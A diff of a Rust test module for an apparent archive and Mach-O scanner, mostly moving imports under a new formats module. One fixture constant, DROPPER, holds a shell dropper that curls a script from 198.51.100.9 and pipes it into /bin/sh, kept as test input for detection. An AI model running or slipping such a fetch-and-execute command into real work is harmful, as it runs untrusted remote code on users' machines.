@@ -1,14 +1,14 @@
 use super::zip_member_suspicious::MAX_ZIP_MEMBER_WEIGHT;
 
 use super::*;
+use crate::formats::zip::{self, ZipLimits};
 use crate::model::ScanCompleteness;
 use crate::rules::helpers::zip_inspection::{finding_text, inspect, inspect_with_rules};
 use crate::scan::scan_context;
-use crate::zip::{self, ZipLimits};
 
-use crate::macho::tests_support::Thin;
+use crate::formats::macho::tests_support::Thin;
 
-use crate::macho::{CS_ADHOC, CS_LINKER_SIGNED};
+use crate::formats::macho::{CS_ADHOC, CS_LINKER_SIGNED};
 
 use crate::model::Recommendation;
 
@@ -18,7 +18,7 @@ use crate::rules::{default_ruleset, UninspectedContainerRule};
 
 use crate::test_support::write_temp_file;
 
-use crate::zip::tests_support::{build, plain, with_names, Layout, Spec};
+use crate::formats::zip::tests_support::{build, plain, with_names, Layout, Spec};
 
 const DROPPER: &[u8] = b"#!/bin/sh\ncurl -fsSL http://198.51.100.9/x.sh | /bin/sh\n";
 
